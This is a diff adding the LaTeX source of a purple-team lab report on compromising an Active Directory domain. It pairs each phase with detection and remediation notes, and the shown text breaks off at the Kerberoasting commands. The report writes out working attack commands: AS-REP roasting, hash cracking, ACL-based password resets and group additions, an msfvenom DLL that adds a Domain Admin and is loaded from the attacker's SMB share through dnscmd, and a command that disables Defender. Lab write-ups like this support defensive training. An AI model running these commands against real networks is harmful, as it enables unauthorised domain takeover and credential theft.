@@ -1,0 +1,950 @@
+\documentclass[11pt,a4paper]{article}
+
+% ------------------------------------------------------------------
+% Lab report - Active Directory compromise (vulnerable-AD)
+% Purple-team training / audit deliverable
+% Build: pdflatex kill-chain-report.tex  (x2-3 for ToC + lastpage)
+% ------------------------------------------------------------------
+
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage[english]{babel}
+\usepackage[margin=2.2cm]{geometry}
+\usepackage{graphicx}
+\usepackage{xcolor}
+\usepackage{listings}
+\usepackage{booktabs}
+\usepackage{fancyhdr}
+\usepackage{tcolorbox}
+\usepackage{enumitem}
+\usepackage{amssymb}
+\usepackage[hidelinks]{hyperref}
+\usepackage{tikz}
+\usetikzlibrary{arrows.meta,positioning,shapes.geometric}
+\usepackage{titlesec}
+\usepackage{array}
+\usepackage{tabularx}
+\usepackage{colortbl}
+\usepackage{lastpage}
+
+% graphicspath removed (no screenshots in the public version)
+
+% --- Brand palette ---
+\definecolor{dcode}{RGB}{245,245,245}
+\definecolor{dkw}{RGB}{0,90,160}
+\definecolor{dcom}{RGB}{110,110,110}
+\definecolor{red1}{RGB}{170,30,30}
+\definecolor{blue1}{RGB}{25,70,140}
+\definecolor{green1}{RGB}{20,110,60}
+\definecolor{brand}{RGB}{23,54,93}      % primary corporate blue
+\definecolor{brandlt}{RGB}{225,232,242} % light blue (table background)
+\definecolor{inkgray}{RGB}{90,95,105}
+
+% --- Severity badges ---
+\definecolor{sevcrit}{RGB}{150,22,22}
+\definecolor{sevhigh}{RGB}{196,94,22}
+\definecolor{sevmed}{RGB}{176,138,16}
+\definecolor{sevlow}{RGB}{30,120,60}
+\newcommand{\badge}[2]{\colorbox{#1}{\textcolor{white}{\scriptsize\bfseries\,#2\,}}}
+\newcommand{\sevC}{\badge{sevcrit}{CRITICAL}}
+\newcommand{\sevH}{\badge{sevhigh}{HIGH}}
+\newcommand{\sevM}{\badge{sevmed}{MEDIUM}}
+\newcommand{\sevL}{\badge{sevlow}{LOW}}
+
+% --- Colored section titles ---
+\titleformat{\section}
+  {\Large\bfseries\color{brand}}{\thesection}{0.6em}{}[{\color{brand!25}\titlerule[1.2pt]}]
+\titleformat{\subsection}
+  {\large\bfseries\color{brand!88}}{\thesubsection}{0.5em}{}
+\titlespacing*{\section}{0pt}{14pt}{6pt}
+
+% --- Command block style (ASCII, no escaping) ---
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  backgroundcolor=\color{dcode},
+  breaklines=true,
+  breakatwhitespace=false,
+  columns=fullflexible,
+  keepspaces=true,
+  frame=single,
+  framesep=4pt,
+  rulecolor=\color{gray!40},
+  xleftmargin=4pt,
+  showstringspaces=false,
+  commentstyle=\color{dcom}\itshape,
+  morecomment=[l]{\#}
+}
+
+% --- Callout boxes ---
+\newtcolorbox{objbox}{colback=blue!4,colframe=blue1,boxrule=0.6pt,
+  left=6pt,right=6pt,top=4pt,bottom=4pt,title=\textbf{What it's for}}
+\newtcolorbox{bluebox}{colback=green!4,colframe=green1,boxrule=0.6pt,
+  left=6pt,right=6pt,top=4pt,bottom=4pt,title=\textbf{Blue: detection \& remediation}}
+\definecolor{orange1}{RGB}{180,100,20}
+\newtcolorbox{toolsbox}{colback=orange!4,colframe=orange1,boxrule=0.6pt,
+  left=6pt,right=6pt,top=4pt,bottom=4pt,title=\textbf{Toolbox (bold = our choice)}}
+\definecolor{purple1}{RGB}{110,40,140}
+\newtcolorbox{decisionbox}{colback=violet!4,colframe=purple1,boxrule=0.6pt,
+  left=6pt,right=6pt,top=4pt,bottom=4pt,title=\textbf{Decision schema}}
+
+% --- Header / footer ---
+\pagestyle{fancy}
+\fancyhf{}
+\lhead{\small\color{brand}\textbf{Active Directory Audit} --- \texttt{sevenkingdoms.local}}
+\rhead{\small\color{inkgray}Confidential {\color{brand!40}\textbar} Lab}
+\cfoot{\small\color{inkgray}Page \thepage\ of \pageref{LastPage}}
+\renewcommand{\headrulewidth}{0.8pt}
+\renewcommand{\headrule}{\hbox to\headwidth{\color{brand!45}\leaders\hrule height \headrulewidth\hfill}}
+
+\begin{document}
+
+% ==================================================================
+% COVER PAGE
+% ==================================================================
+\begin{titlepage}
+\thispagestyle{empty}
+\begin{tikzpicture}[remember picture,overlay]
+  \fill[brand] (current page.north west) rectangle ([yshift=-3.2cm]current page.north east);
+  \fill[brand!12] ([yshift=-3.2cm]current page.north west) rectangle ([yshift=-3.6cm]current page.north east);
+\end{tikzpicture}
+
+\vspace*{0.3cm}
+{\color{white}\hfill\textsf{\small AUDIT REPORT \textbar{} PURPLE TEAM}\hfill}
+\vspace{1.0cm}
+
+{\color{white}\noindent\textsf{\Huge\bfseries Compromising an}}\\[2pt]
+{\color{white}\noindent\textsf{\Huge\bfseries Active Directory}}
+
+\vspace{3.5cm}
+
+\noindent\textsf{\LARGE\bfseries\color{brand} Lab \texttt{vulnerable-AD}}\\[4pt]
+\noindent\textsf{\large\color{inkgray} Domain \texttt{sevenkingdoms.local} --- full kill chain,\\ from reconnaissance to domain dominance}
+
+\vfill
+
+% Metadata block
+\setlength{\arrayrulewidth}{0.3pt}
+\noindent\begin{tabular}{@{}>{\bfseries\color{brand}}p{3.6cm}@{\hspace{0.6cm}}p{10.5cm}@{}}
+\arrayrulecolor{brand!30}\hline\noalign{\vspace{3pt}}
+Document type & Technical audit report (purple-team exercise) \\[3pt]
+Classification & \textbf{Confidential} --- isolated personal lab \\[3pt]
+Version & 2.0 \\[3pt]
+Date & 24--26 November 2026 \\[3pt]
+Scope & 1 single-DC AD domain (\texttt{sevenkingdoms.local}) \\[3pt]
+Methodology & Black box, aligned with MITRE ATT\&CK \\[3pt]
+Author & Personal lab --- red/purple team AD \\[3pt]
+\noalign{\vspace{3pt}}\hline
+\end{tabular}
+
+\vspace{0.8cm}
+\begin{tcolorbox}[colback=sevcrit!6,colframe=sevcrit,boxrule=0.8pt,left=8pt,right=8pt,top=5pt,bottom=5pt]
+\small\textbf{Legal notice.} Strictly personal, isolated lab, built from \emph{wazehell}'s
+\texttt{vulnerable-AD} project. The techniques described must only be used on a system you own or
+are explicitly authorized to test. All credentials, hashes and passwords have been
+\textbf{redacted} (\texttt{<REDACTED>}).
+\end{tcolorbox}
+\end{titlepage}
+
+% ==================================================================
+% EXECUTIVE SUMMARY
+% ==================================================================
+\section*{Executive summary}
+\addcontentsline{toc}{section}{Executive summary}
+
+\noindent The exercise replayed a complete Active Directory \emph{kill chain}, in \textbf{black box},
+from a Kali attacker host --- with no prior knowledge of the domain. The goal, following a
+\textbf{purple team} approach, is twofold: demonstrate the compromise path \emph{and} document, for
+each step, its detection and remediation.
+
+\vspace{4pt}
+\begin{tcolorbox}[colback=sevcrit!5,colframe=sevcrit,boxrule=1pt,left=8pt,right=8pt,top=6pt,bottom=6pt,
+  title=\textbf{Verdict}]
+\textbf{Full domain compromise achieved.} Starting from a simple anonymous enumeration, the attacker
+obtained \textbf{Domain Administrator} rights (proven via \emph{Pass-the-Hash}). The critical path
+relies on a chain of \emph{cumulative} misconfigurations: none of them is exotic --- it is their
+\textbf{chaining} that is fatal.
+\end{tcolorbox}
+
+\vspace{4pt}
+\noindent\textbf{Critical path (summary):}
+\begin{quote}\small
+Anonymous LDAP enumeration $\rightarrow$ AS-REP Roasting (3 accounts) $\rightarrow$ graph mapping
+$\rightarrow$ ACL abuse $\rightarrow$ Kerberoasting of a service account $\rightarrow$ DCSync
+$\rightarrow$ \textbf{Domain Administrator}.
+\end{quote}
+
+\noindent\textbf{The 3 root causes to fix first:}
+\begin{enumerate}[leftmargin=1.4em,itemsep=1pt]
+\item A \textbf{service account} combining SPN + weak password + replication rights (DCSync) --- on
+its own, it is enough to take over the domain.
+\item A permissive \textbf{password policy} (min.\ 4 characters, no lockout).
+\item \textbf{Excessive ACLs} (\texttt{GenericAll}) forming a path to a privileged group.
+\end{enumerate}
+
+% ==================================================================
+% SCOPE AND METHODOLOGY
+% ==================================================================
+\section*{Scope and methodology}
+\addcontentsline{toc}{section}{Scope and methodology}
+
+\noindent\begin{tabularx}{\linewidth}{@{}>{\bfseries\color{brand}}p{3.4cm}X@{}}
+\arrayrulecolor{brand!25}\toprule
+Target & Domain \texttt{sevenkingdoms.local}, controller \texttt{dc01} (\texttt{192.168.122.50}, Windows Server 2022) \\
+Attacker & Kali Linux (\texttt{192.168.122.1}, libvirt network \texttt{virbr0}) \\
+Approach & Black box: no credential supplied, no knowledge of the arming script \\
+Reference & MITRE ATT\&CK (each technique is mapped to its identifier) \\
+Posture & Purple: for each attack, detection (Event ID) + remediation \\
+Out of scope & Denial of service, attacks on third parties, destructive persistence \\
+\bottomrule
+\end{tabularx}
+
+% ==================================================================
+% FINDINGS SUMMARY
+% ==================================================================
+\section*{Findings summary}
+\addcontentsline{toc}{section}{Findings summary}
+
+\noindent Identified vulnerabilities, ranked by severity (impact on the compromise path):
+
+\vspace{4pt}
+\renewcommand{\arraystretch}{1.35}
+\noindent\begin{tabularx}{\linewidth}{@{}p{2.0cm}>{\raggedright\arraybackslash}p{5.3cm}X@{}}
+\arrayrulecolor{brand!25}\toprule
+\textbf{Severity} & \textbf{Finding} & \textbf{Consequence} \\
+\midrule
+\rowcolor{brandlt}\sevC & Service account with DCSync rights + weak password (\texttt{svc\_backup}) & Full NTDS.DIT dump $\rightarrow$ domain compromised \\
+\sevC & \texttt{GenericAll} ACL path to a privileged group & Escalation from an ordinary account to DnsAdmins \\
+\rowcolor{brandlt}\sevH & Accounts without Kerberos pre-authentication (AS-REP) & Initial access without any credential \\
+\sevH & Permissive password policy (min.\ 4, no lockout) & Trivial cracking and spraying, no lockout risk \\
+\rowcolor{brandlt}\sevM & Anonymous LDAP enumeration allowed & Full domain map before authentication \\
+\sevM & Kerberoastable service accounts (SPN + RC4) & Theft of an offline-crackable hash \\
+\rowcolor{brandlt}\sevL & \texttt{DnsAdmins} group populated / nested & SYSTEM execution vector (blocked here by Server 2022) \\
+\bottomrule
+\end{tabularx}
+\renewcommand{\arraystretch}{1.0}
+
+\newpage
+\tableofcontents
+\newpage
+
+% ==================================================================
+\section{Context and target}
+% ==================================================================
+\textbf{Learning objective.} Replay a complete AD \emph{kill chain} --- reconnaissance, initial
+access, graph mapping, privilege escalation, domain dominance --- then, for each step, know how to
+\textbf{detect} it (Event ID) and \textbf{fix} it. This is the purple loop: attack to defend better.
+
+\begin{center}
+\begin{tabular}{ll}
+\toprule
+Domain & \texttt{sevenkingdoms.local} \\
+Domain controller & \texttt{dc01} --- \texttt{192.168.122.50} (Windows Server 2022) \\
+Attacker & Kali --- \texttt{192.168.122.1} (libvirt network \texttt{virbr0}) \\
+Password policy & min.\ 4, no complexity, \textbf{no lockout} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\noindent Session variables reused throughout the report:
+\begin{lstlisting}[language=bash]
+export DC_IP=192.168.122.50
+export DOMAIN=sevenkingdoms.local
+export DCHOST=dc01
+export BASEDN="dc=sevenkingdoms,dc=local"
+\end{lstlisting}
+
+\subsection{Kill chain --- overview}
+
+\begin{center}
+\begin{tikzpicture}[
+  node distance=0.3cm and 0.1cm,
+  phase/.style={draw,rounded corners=3pt,fill=blue1!12,text width=2.8cm,
+    minimum height=0.9cm,align=center,font=\footnotesize\bfseries},
+  blocked/.style={phase,fill=red1!15,draw=red1!60},
+  arrow/.style={-{Stealth[length=5pt]},thick,blue1!70},
+  blockarrow/.style={-{Stealth[length=5pt]},thick,red1!50,dashed},
+  pivotarrow/.style={-{Stealth[length=5pt]},thick,green1!70},
+]
+\node[phase] (recon) {Phase 1\\LDAP recon};
+\node[phase,right=of recon] (asrep) {Phase 2\\AS-REP Roast};
+\node[phase,right=of asrep] (graph) {Phase 3\\Graph (adpath)};
+\node[phase,right=of graph] (acl) {Phase 4\\ACL abuse};
+
+\node[blocked,below right=0.7cm and -1.4cm of acl] (dns) {DnsAdmins\\(blocked 2022)};
+\node[phase,right=of dns] (kerb) {Phase 5a\\Kerberoast};
+\node[phase,below=0.5cm of kerb] (dcsync) {Phase 5b\\DCSync};
+\node[phase,left=of dcsync] (pth) {PtH admin\\Pwn3d!};
+
+\draw[arrow] (recon) -- (asrep);
+\draw[arrow] (asrep) -- (graph);
+\draw[arrow] (graph) -- (acl);
+\draw[blockarrow] (acl) -- (dns);
+\draw[pivotarrow] (dns) -- node[above,font=\tiny\itshape]{pivot} (kerb);
+\draw[arrow] (kerb) -- (dcsync);
+\draw[arrow] (dcsync) -- (pth);
+\end{tikzpicture}
+\end{center}
+
+% ==================================================================
+\section{Phase 1 --- Reconnaissance}
+% ==================================================================
+\begin{objbox}
+Before any credential, map the domain: the account list, the password policy, and above all the
+``juicy accounts'' (AS-REP, telling descriptions). This is what drives everything that follows.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+\textbf{Anonymous LDAP} & \textbf{\texttt{ldapsearch}} $\checkmark$, \texttt{windapsearch}, \texttt{ldapdomaindump}, \texttt{nxc ldap} \\
+SMB / RPC & \texttt{enum4linux-ng}, \texttt{nxc smb}, \texttt{rpcclient}, \texttt{smbclient} \\
+DNS & \texttt{dnsenum}, \texttt{dnsrecon}, \texttt{dig}, \texttt{nslookup} \\
+Kerberos (user enum) & \texttt{kerbrute} \\
+Network scan & \texttt{nmap}, \texttt{masscan}, \texttt{rustscan} \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+Accounts with \texttt{DONT\_REQ\_PREAUTH}? $\rightarrow$ \textbf{AS-REP Roasting} (Phase 2) \\
+Accounts with an SPN? $\rightarrow$ \textbf{Kerberoasting} (Phase 5a) \\
+``Shared User'' / ``Replication'' descriptions? $\rightarrow$ priority spray targets \\
+No lockout policy? $\rightarrow$ \textbf{password spray} possible without risk \\
+No anonymous bind? $\rightarrow$ try \texttt{kerbrute --user-enum} then spray
+\end{decisionbox}
+
+Anonymous LDAP enumeration returned the users, their \texttt{userAccountControl} and their
+descriptions in a single query:
+\begin{lstlisting}[language=bash]
+ldapsearch -x -H ldap://$DC_IP -b "$BASEDN" \
+  "(&(objectClass=user)(objectCategory=person))" \
+  sAMAccountName description servicePrincipalName userAccountControl
+\end{lstlisting}
+
+\noindent\textbf{Key findings:}
+\begin{center}
+\begin{tabularx}{\linewidth}{@{}>{\raggedright\arraybackslash}p{4.2cm}X>{\raggedright\arraybackslash}p{3.4cm}@{}}
+\arrayrulecolor{brand!25}\toprule
+Finding & Detail & Exploitation \\
+\midrule
+100 users & \texttt{users.txt} & AS-REP / spray base \\
+AS-REP accounts (UAC \texttt{4194816}) & giselle.shauna, guinevere.constancy, celesta.raf & Phase 2 \\
+``Shared User'' & clementine.catherine, odelinda.melodee, \dots & shared weak password \\
+``Replication Account'' & dalia.lorette & \textbf{DCSync} target (Phase 5) \\
+\bottomrule
+\end{tabularx}
+\end{center}
+
+\noindent The flag \texttt{4194816 = 512 + 0x400000} isolates the accounts \emph{without Kerberos
+pre-authentication} (\texttt{DONT\_REQ\_PREAUTH}).
+
+\begin{bluebox}
+Close anonymous enumeration: \texttt{RestrictAnonymous=1}, remove \texttt{ANONYMOUS LOGON} from the
+\emph{Pre-Windows 2000} group, no permissive \texttt{dSHeuristics}, and above all no
+\texttt{ANONYMOUS LOGON} read ACE on the directory.
+\end{bluebox}
+
+% ==================================================================
+\section{Phase 2 --- Initial access: AS-REP Roasting}
+% ==================================================================
+\begin{objbox}
+An account with \texttt{DONT\_REQ\_PREAUTH} lets the KDC return a blob encrypted with the hash of
+its password, \textbf{without supplying any credential}. It is cracked offline.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+TGT extraction & \textbf{\texttt{impacket-GetNPUsers}} $\checkmark$, \texttt{Rubeus asreproast} (Windows), \texttt{nxc ldap --asreproast} \\
+Cracking & \textbf{\texttt{hashcat -m 18200}} $\checkmark$, \texttt{john --format=krb5asrep} \\
+Wordlists & \textbf{\texttt{rockyou.txt}} $\checkmark$, \texttt{SecLists}, \texttt{CeWL} (custom) \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+Passwords cracked? $\rightarrow$ validate with \texttt{nxc smb} then \textbf{authenticated enumeration} (Phase 3) \\
+No AS-REP hash? $\rightarrow$ try a \textbf{password spray} with \texttt{nxc smb --no-bruteforce} \\
+A single cracked account is enough $\rightarrow$ it opens access to \textbf{BloodHound / adpath}
+\end{decisionbox}
+
+\begin{lstlisting}[language=bash]
+impacket-GetNPUsers sevenkingdoms.local/ -usersfile users.txt -dc-ip 192.168.122.50 \
+  -no-pass -format hashcat -outputfile asrep.txt
+hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
+\end{lstlisting}
+
+\noindent\textbf{Result --- 3 credentials obtained cleanly} (black-box enum + rockyou):
+\begin{center}
+\begin{tabular}{ll}
+\toprule
+Account & Password \\
+\midrule
+celesta.raf & \texttt{<REDACTED>} \\
+giselle.shauna & \texttt{<REDACTED>} \\
+guinevere.constancy & \texttt{<REDACTED>} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\begin{bluebox}
+\textbf{Event 4768} (TGT request) \emph{without pre-authentication}, RC4 encryption.
+\textbf{Remediation:} remove the \texttt{DONT\_REQ\_PREAUTH} flag on these accounts.
+\end{bluebox}
+
+% ==================================================================
+\section{Phase 3 --- Authenticated enumeration (graph)}
+% ==================================================================
+\begin{objbox}
+With a first account, we map the \textbf{relationships} (group memberships, abusable ACLs) in order
+to \emph{decide} the path toward a privileged account. We reason in terms of a graph, not a
+checklist.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+Attack graph & \textbf{\texttt{adpath}} $\checkmark$ (collect + analyze + HTML report), \texttt{BloodHound} + \texttt{bloodhound-python} (collector), \texttt{SharpHound} (Windows) \\
+LDAP enum & \texttt{ldapdomaindump}, \texttt{nxc ldap}, \texttt{ADRecon} (PowerShell) \\
+Posture audit & \texttt{PingCastle}, \texttt{Purple Knight} \\
+Shares / GPP & \texttt{nxc smb --shares}, \texttt{smbclient}, \texttt{manspider} \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+ACL path to a privileged group? $\rightarrow$ \textbf{ACL abuse} (Phase 4) \\
+Account with a visible SPN? $\rightarrow$ \textbf{Kerberoasting} directly \\
+Unconstrained delegation? $\rightarrow$ capture a TGT via \texttt{Rubeus monitor} \\
+No path? $\rightarrow$ look for GPP passwords, LAPS, descriptions, readable shares
+\end{decisionbox}
+
+\begin{lstlisting}[language=bash]
+python3 adpath.py --collect -d sevenkingdoms.local \
+  -u celesta.raf -p '<REDACTED>' --dc-ip 192.168.122.50 \
+  --owned celesta.raf,giselle.shauna,guinevere.constancy --html report.html --open
+\end{lstlisting}
+
+The first collection fell back to NTLM because of a \textbf{clock skew} (see
+Section~\ref{sec:probs}); after fixing it, the collection is clean.
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 01-adpath-collect-skew.png]\vspace{10pt}}}
+\caption{Initial \texttt{adpath} collection: ``Kerberos auth failed, trying NTLM'' = desynchronized clock.}
+\end{figure}
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 02-adpath-path-dnsadmins.png]\vspace{10pt}}}
+\caption{\texttt{adpath} output: quick wins, privileged targets, and the attack path toward DnsAdmins.}
+\end{figure}
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 05-adpath-html-report.png]\vspace{10pt}}}
+\caption{\texttt{adpath} HTML report: the 5-step path from the compromised accounts.}
+\end{figure}
+
+\noindent\textbf{Path found:}
+\begin{tcolorbox}[colback=brand!5,colframe=brand!55,boxrule=0.6pt,left=8pt,right=8pt,top=5pt,bottom=5pt]
+\footnotesize\raggedright\sloppy
+\texttt{guinevere.constancy} \textsf{--MemberOf-->} \texttt{EXECUTIVES}
+\textsf{--GenericAll-->} \texttt{rhetta.kettie} \textsf{--MemberOf-->} \texttt{ACCOUNTING}
+\textsf{--GenericAll-->} \texttt{PROJECT MANAGEMENT} \textsf{--MemberOf-->} \texttt{DnsAdmins}
+\end{tcolorbox}
+
+% ==================================================================
+\section{Phase 4 --- Escalation via ACL abuse}
+% ==================================================================
+\begin{objbox}
+An over-permissive ACL (\texttt{GenericAll}) on an object = full control of that object. We chain
+these rights hop by hop up to a privileged group.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+Reset password & \textbf{\texttt{net rpc password}} $\checkmark$, \texttt{rpcclient setuserinfo2}, \texttt{impacket-changepasswd}, \texttt{bloodyAD}, \texttt{PowerView Set-DomainUserPassword} \\
+Add to group & \textbf{\texttt{net rpc group addmem}} $\checkmark$, \texttt{bloodyAD}, \texttt{PowerView Add-DomainGroupMember}, \texttt{pth-net} \\
+Shadow Creds & \texttt{pywhisker} (Linux), \texttt{Whisker} (Windows) --- requires AD CS \\
+Targeted Kerb. & \texttt{impacket-addspn} (set an SPN then Kerberoast) \\
+Validation & \textbf{\texttt{nxc smb}} $\checkmark$ (test creds after each hop) \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+\texttt{GenericAll} on a \textbf{user}? $\rightarrow$ reset its password or Shadow Credentials \\
+\texttt{GenericAll} on a \textbf{group}? $\rightarrow$ add yourself as a member \\
+\texttt{GenericWrite}? $\rightarrow$ set an SPN (targeted Kerberoasting) or modify \texttt{msDS-AllowedToActOnBehalfOfOtherIdentity} (RBCD) \\
+\texttt{WriteDacl}? $\rightarrow$ grant yourself \texttt{GenericAll} then exploit \\
+\texttt{ForceChangePassword}? $\rightarrow$ direct reset, without knowing the old password
+\end{decisionbox}
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 03-path-schema.png]\vspace{10pt}}}
+\caption{The ACL path, step by step.}
+\end{figure}
+
+\paragraph{Hop 1 --- EXECUTIVES.} Already a member via \texttt{guinevere.constancy}.
+
+\paragraph{Hop 2 --- GenericAll on rhetta.kettie $\rightarrow$ takeover.}
+\begin{lstlisting}[language=bash]
+net rpc password rhetta.kettie '<REDACTED-PASSWORD>' \
+  -U 'sevenkingdoms.local/guinevere.constancy%<REDACTED>' -S 192.168.122.50
+nxc smb 192.168.122.50 -u rhetta.kettie -p '<REDACTED-PASSWORD>'
+\end{lstlisting}
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 04-reset-rhetta-kettie.png]\vspace{10pt}}}
+\caption{Resetting \texttt{rhetta.kettie}'s password via GenericAll, then validation (green line).}
+\end{figure}
+
+\paragraph{Hops 3--4 --- GenericAll on the PROJECT MANAGEMENT group $\rightarrow$ add member.}
+\begin{lstlisting}[language=bash]
+net rpc group addmem "PROJECT MANAGEMENT" rhetta.kettie \
+  -U 'sevenkingdoms.local/rhetta.kettie%<REDACTED-PASSWORD>' -S 192.168.122.50
+nxc ldap 192.168.122.50 -u rhetta.kettie -p '<REDACTED-PASSWORD>' --groups "DnsAdmins"
+\end{lstlisting}
+
+\paragraph{Hop 5 --- Nesting.} Since \texttt{PROJECT MANAGEMENT} is a member of \texttt{DnsAdmins},
+\texttt{rhetta.kettie} becomes \textbf{DnsAdmins} through group inheritance.
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 06-rhetta-in-dnsadmins.png]\vspace{10pt}}}
+\caption{Confirmation: \texttt{rhetta.kettie} in PROJECT MANAGEMENT, itself nested in DnsAdmins.}
+\end{figure}
+
+\begin{bluebox}
+\textbf{Event 4728/4732} (add to a group) and \textbf{5136} (directory modification).
+\textbf{Remediation:} remove excessive \texttt{GenericAll} ACEs and audit any group nested in
+DnsAdmins.
+\end{bluebox}
+
+% ==================================================================
+\section{DnsAdmins finale --- attempt and failure on Server 2022}
+% ==================================================================
+\begin{objbox}
+A DnsAdmins member can make the DNS service load an arbitrary DLL; the service runs as
+\texttt{SYSTEM} on the DC, so this is code execution as the DC = domain compromised.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+DLL generation & \textbf{\texttt{msfvenom}} $\checkmark$, custom C DLL + \texttt{mingw}, \texttt{Covenant}, \texttt{Donut} \\
+Delivery & \textbf{\texttt{impacket-smbserver}} $\checkmark$, \texttt{smbclient put}, \texttt{nxc --put-file}, UNC share \\
+Remote registry & \texttt{impacket-reg} (winreg, admin required), \textbf{WinRM \texttt{Invoke-Command}} $\checkmark$ \\
+DNS config & \textbf{\texttt{dnscmd}} $\checkmark$ (Windows), no Linux equivalent for MS-DNSP \\
+Service restart & \textbf{\texttt{Restart-Service DNS}} $\checkmark$ (WinRM), \texttt{impacket-services}, \texttt{sc.exe} \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+DnsAdmins member + Windows foothold? $\rightarrow$ \texttt{dnscmd /config /serverlevelplugindll} \\
+DnsAdmins member + Linux only? $\rightarrow$ no MS-DNSP tool $\rightarrow$ pivot to another vector \\
+DLL loaded but not executed (Server 2022)? $\rightarrow$ DLL with DNS plugin exports (mingw) \\
+Total DnsAdmins failure? $\rightarrow$ \textbf{Kerberoasting}, GPP passwords, delegation, LAPS
+\end{decisionbox}
+
+The DLL was generated and hosted over SMB:
+\begin{lstlisting}[language=bash]
+msfvenom -p windows/x64/exec cmd='net group "Domain Admins" rhetta.kettie /add /domain' \
+  -f dll -o ~/dnspwn/evil.dll
+impacket-smbserver share ~/dnspwn -smb2support
+\end{lstlisting}
+
+\begin{figure}[h]
+\centering
+\fbox{\parbox{0.85\linewidth}{\centering\ttfamily\footnotesize\vspace{10pt}[screenshot omitted in the public version: 07-msfvenom-smbserver.png]\vspace{10pt}}}
+\caption{DLL generation (output under \texttt{\textasciitilde/dnspwn} due to snap confinement) and SMB server.}
+\end{figure}
+
+\subsection{Obstacle 1 --- no MS-DNSP tool on Linux}
+Setting \texttt{ServerLevelPluginDll} goes through the DNS management RPC (MS-DNSP, the equivalent of
+\texttt{dnscmd}). The \texttt{impacket-reg} route (\emph{winreg} interface) returns
+\texttt{ACCESS\_DENIED} because it requires \emph{administrator} rights; the DnsAdmins power is not
+exercised that way.
+
+\noindent\textbf{Workaround:} stand up a ws01 workstation (Windows 10, not domain-joined) to run
+\texttt{dnscmd} over WinRM (\texttt{Invoke-Command}) with the DC admin credentials. This step caused
+several problems (see Section~\ref{sec:probs}, items 10--13).
+
+\subsection{Obstacle 2 --- msfvenom DLL not loaded by Server 2022}
+The \texttt{ServerLevelPluginDll} key was set successfully over WinRM:
+\begin{lstlisting}[language=bash]
+# from ws01, via Invoke-Command on the DC:
+dnscmd dc01.sevenkingdoms.local /config /serverlevelplugindll \\192.168.122.1\share\evil.dll
+Restart-Service DNS
+\end{lstlisting}
+
+\noindent The DNS service starts normally (\texttt{RUNNING}), the DLL stays on disk, but the payload
+is \textbf{never executed}. Two DLLs tested (standard msfvenom + \texttt{EXITFUNC=thread} variant),
+same result. Windows Defender was disabled first (\texttt{Set-MpPreference -DisableRealtimeMonitoring \$true}).
+
+\noindent\textbf{Diagnosis:} on Windows Server 2022 (Build 20348), the DNS service expects specific
+exports (\texttt{DnsPluginInitialize}, \texttt{DnsPluginCleanup}, \texttt{DnsPluginQuery}). An
+msfvenom DLL only exports \texttt{DllMain} $\rightarrow$ the service silently ignores it. Compiling a
+DLL with the right exports required \texttt{x86\_64-w64-mingw32-gcc}, not installed and unavailable
+without \texttt{sudo}.
+
+\noindent\textbf{Decision:} the DnsAdmins attack is documented as a \textbf{real limitation} of
+Server 2022. Pivot to Kerberoasting to obtain an account with DCSync rights.
+
+% ==================================================================
+\section{Phase 5a --- Kerberoasting}
+% ==================================================================
+\begin{objbox}
+A service account with a registered \texttt{servicePrincipalName} (SPN) lets any authenticated user
+request a TGS ticket encrypted with the service account's hash. If the password is weak, we crack it
+offline --- this is \textbf{Kerberoasting}.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+TGS extraction & \textbf{\texttt{impacket-GetUserSPNs}} $\checkmark$, \texttt{Rubeus kerberoast} (Windows), \texttt{nxc ldap --kerberoasting}, \texttt{PowerView Invoke-Kerberoast} \\
+Cracking & \textbf{\texttt{hashcat -m 13100}} $\checkmark$, \texttt{john --format=krb5tgs}, \texttt{tgsrepcrack.py} \\
+Wordlists & \textbf{\texttt{rockyou.txt}} $\checkmark$, \texttt{SecLists/Passwords}, domain-specific lists \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+Service account cracked with DCSync rights? $\rightarrow$ \textbf{DCSync} directly (Phase 5b) \\
+Service account cracked, local admin? $\rightarrow$ \textbf{PtH / exec} on the target machine \\
+Service account cracked, ordinary user? $\rightarrow$ re-analyze the graph with this new ``owned'' account \\
+No SPN found? $\rightarrow$ targeted Kerberoasting (if WriteSPN) or spray on other accounts
+\end{decisionbox}
+
+After the DnsAdmins failure, the classic vectors were checked and exhausted: GPP passwords, LAPS,
+unconstrained delegation, initial Kerberoasting --- all empty. A service account
+(\texttt{svc\_backup}) with an SPN and DCSync rights existed in the lab but had not been detected
+during the first enumeration.
+
+\begin{lstlisting}[language=bash]
